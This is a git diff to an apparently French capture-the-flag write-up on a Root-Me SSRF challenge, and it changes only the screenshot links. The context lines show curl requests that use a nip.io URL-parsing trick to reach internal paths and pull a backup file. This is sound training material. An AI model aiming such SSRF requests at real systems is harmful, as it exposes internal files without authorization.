@@ -95,7 +95,8 @@ Ainsi, `.127.0.0.1.nip.io` se résout en `127.0.0.1`.
 
 ```bash
 curl -v --path-as-is "http://challenge01.root-me.org:59094/dir_enum@.127.0.0.1.nip.io/uploads/"
-<img width="973" height="280" alt="ssrfphto" src="https://github.com/user-attachments/assets/434b715c-4e5e-43ba-822a-d752cc274c04" />
+<img width="973" height="280" alt="ssrfphto" src="https://github.com/user-attachments/assets/93d415d5-edae-4178-ba4a-3dd27c464cd0" />
+
 
 ```
 
@@ -117,7 +118,8 @@ Deux fichiers de sauvegarde sont présents.
 
 ```bash
 curl --path-as-is "http://challenge01.root-me.org:59094/dir_enum@.127.0.0.1.nip.io/uploads/nconf.bak"
-<img width="1143" height="644" alt="image" src="https://github.com/user-attachments/assets/175e0b38-c12e-447e-80f6-12be1a9b42c4" />
+<img width="1120" height="644" alt="knklnkleeeee" src="https://github.com/user-attachments/assets/d76aa3eb-d121-46a0-af69-59bf6cc2ab53" />
+
 
 ```
 
